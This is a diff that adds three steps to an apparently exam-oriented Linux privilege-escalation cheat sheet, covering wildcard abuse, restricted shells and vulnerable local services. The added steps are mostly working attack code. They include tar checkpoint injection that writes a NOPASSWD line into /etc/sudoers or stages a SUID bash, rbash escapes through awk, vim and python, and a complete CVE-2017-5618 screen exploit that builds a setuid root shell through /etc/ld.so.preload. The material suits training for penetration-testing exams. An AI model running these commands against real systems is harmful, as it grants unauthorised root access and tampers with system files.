@@ -285,6 +285,98 @@ chmod +x /tmp/linpeas.sh
 
 <b>Look for:</b> recurring root commands with relative paths, writable scripts, or credentials in arguments.<br /><b>Decision:</b> a repeating job appears → Step 10.<br /><b>Next:</b> modify the target of the job.<br /><b>Common mistake:</b> running pspy for 30 seconds. Cron fires on the minute — watch for at least 2-3 minutes.<br /><b>Evidence:</b> the command line of the job you hijacked.
 
+## Wildcards, restricted shells and vulnerable services
+
+### Step 22 — Exploit a wildcard in a privileged command
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```bash
+grep -rnw "\*" /etc/cron* /etc/crontab /var/spool/cron/crontabs/ 2>/dev/null
+grep -rnE "\b(tar|rsync|chown|chmod|zip)\b.*(\*|\?)" /etc /var/spool/cron /opt /usr/local 2>/dev/null
+```
+
+```bash
+cd <PATH>
+echo 'echo "$(whoami) ALL=(root) NOPASSWD: ALL" >> /etc/sudoers' > root.sh
+chmod +x root.sh
+touch -- "--checkpoint=1"
+touch -- "--checkpoint-action=exec=sh root.sh"
+ls -la -- --*
+sudo -l
+```
+
+```bash
+# alternative: stage a SUID bash instead of editing sudoers
+echo -e '#!/bin/sh\ncp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' > shell.sh
+chmod +x shell.sh
+touch -- "--checkpoint-action=exec=sh shell.sh"
+/tmp/rootbash -p
+```
+
+<b>Look for:</b> a root cron or timer that runs <code>tar</code>, <code>rsync</code>, <code>chown</code> or <code>zip</code> with <code>*</code> in a directory you can write to. The filename becomes an option because the shell expands the glob before the program parses its arguments.<br /><b>Decision:</b> injection files appear in the directory → wait for the next schedule and check <code>sudo -l</code>. The command names every file explicitly, or runs in a directory you cannot write → wildcard abuse does not apply; go back to Step 10.<br /><b>Next:</b> Step 02 to use the new sudo right, or the SUID commands in Step 05.<br /><b>Common mistake:</b> creating the file without <code>--</code>. <code>touch "--checkpoint=1"</code> creates a file called <code>--checkpoint=1</code> only because of the <code>--</code>; without it, <code>touch</code> treats it as an option and errors.<br /><b>Evidence:</b> the cron line, the injected filenames, and the <code>sudo -l</code> output.
+
+### Step 23 — Escape a restricted shell
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```bash
+echo "$SHELL"; echo "$PATH"
+compgen -c | sort -u | head -50
+echo "$(<flag.txt)"
+while IFS= read -r line; do echo "$line"; done < flag.txt
+```
+
+```bash
+awk 'BEGIN {system("/bin/bash")}'
+vim -c ':!/bin/bash'
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+<b>Look for:</b> <code>rbash</code>, a narrow <code>PATH</code>, no <code>cd</code>, and no redirection. <code>compgen -c</code> lists what the shell still allows.<br /><b>Decision:</b> an allowed interpreter can spawn a process → escape with it. Only file-reading builtins work → read the target file directly (key, flag, config) without leaving the shell. Nothing useful → try the pager escape in an allowed tool (<code>less</code> then <code>!sh</code>, <code>man</code>, <code>find -exec</code>).<br /><b>Next:</b> Step 02 once you have a normal shell.<br /><b>Common mistake:</b> trying <code>cd /</code> or <code>&gt;</code> redirection inside <code>rbash</code>. They are blocked; use a program the shell still allows.<br /><b>Evidence:</b> the shell and <code>PATH</code> output, the allowed command list, and the escape that worked.
+
+### Step 24 — Check local services and installed versions
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```bash
+ss -tulpn
+dpkg -l 2>/dev/null | grep -E "screen|sudo|polkit|pkexec|exim|cups"
+screen -v 2>/dev/null; ls -la "$(command -v screen)" 2>/dev/null
+uname -a; cat /etc/os-release
+```
+
+<b>Look for:</b> a localhost-only service running as root, an old <code>screen</code> (4.5.0), <code>sudo</code> before 1.9.5p2, <code>pkexec</code> before 0.120, or an outdated <code>exim</code>/<code>cups</code>. Version plus a public exploit is the only reason to go down this path.<br /><b>Decision:</b> the exact version is vulnerable and the service runs as root → test it deliberately, with a snapshot where possible. No matching exploit → stay with configuration abuse (Steps 02-18); a service PoC is the last resort.<br /><b>Next:</b> run the specific exploit, then Step 02 to consolidate.<br /><b>Common mistake:</b> firing a kernel or service PoC at an exam host without checking the version. A bad exploit panics the box and the points are gone.<br /><b>Evidence:</b> the version output, the listening service, and the exploit's source and result.
+
+```bash
+# worked example only: SUID screen 4.5.0, CVE-2017-5618
+cat > /tmp/libhax.c <<'EOF'
+#include <stdio.h>
+#include <unistd.h>
+#include <sys/stat.h>
+__attribute__ ((__constructor__))
+void dropshell(void){
+    chown("/tmp/rootshell", 0, 0);
+    chmod("/tmp/rootshell", 04755);
+    unlink("/etc/ld.so.preload");
+}
+EOF
+gcc -fPIC -shared -ldl -o /tmp/libhax.so /tmp/libhax.c
+cat > /tmp/rootshell.c <<'EOF'
+#include <stdio.h>
+#include <unistd.h>
+int main(void){
+    char *args[] = {"/bin/sh", NULL};
+    setuid(0); setgid(0); seteuid(0); setegid(0);
+    execvp(args[0], args);
+}
+EOF
+gcc -o /tmp/rootshell /tmp/rootshell.c
+cd /etc && umask 000 && screen -D -m -L ld.so.preload echo -ne "\x0a/tmp/libhax.so"
+screen -ls
+/tmp/rootshell
+```
+
 ## I. Decision tree: manual to automated
 
 | What you found | Do this | Do <b>not</b> |
@@ -300,6 +392,9 @@ chmod +x /tmp/linpeas.sh
 | <b>Nothing after 20-30 min of manual</b> | Run LinPEAS (Step 20) | Keep repeating the same checks |
 | LinPEAS noisy, nothing conclusive | pspy for 3-5 min (Step 21) | Run kernel exploits blindly |
 | Kernel CVE matches | Read it, then decide (Step 19) | Panic the box on a hunch |
+| Root cron uses `*` in a writable dir | Tar/chown/rsync injection (Step 22) | Ignore the glob |
+| Shell is `rbash` or heavily restricted | Allowed-interpreter escape (Step 23) | Try `cd /` |
+| Old SUID `screen` / `sudo` / `pkexec` | Version check, then exploit (Step 24) | Run the PoC blind |
 
 <b>Hard rule:</b> after 45 minutes without a vector, revert and re-read the enumeration. A fresh look beats a fourth scanner.
 
@@ -356,3 +451,5 @@ chmod +x /tmp/linpeas.sh
 ## O. Verification note
 
 Every command here was checked against locally installed tools where possible; exploitation sequences are standard techniques and are marked <b>Syntax Checked</b> or <b>Documented</b>. Nothing was executed against a live target for this page, so no step is <b>Lab Tested</b>. Kernel-exploit steps are deliberately the last resort because of the risk of crashing an exam machine.
+
+Steps 22-24 were adapted from the private lotus-vault field notes and checked against the local `bash`, `grep`, `compgen`, `awk`, `vim`, `python3`, `ss`, `dpkg` and `gcc`. The SUID `screen` example (CVE-2017-5618) is version-specific and writes to `/etc/ld.so.preload`; treat it as a worked example, confirm the version first, and remove `/tmp/libhax.so`, `/tmp/rootshell` and the preload line afterwards. Wildcard ordering, restricted-shell rules and installed packages are environment dependent, so those steps are <b>Documented</b>.
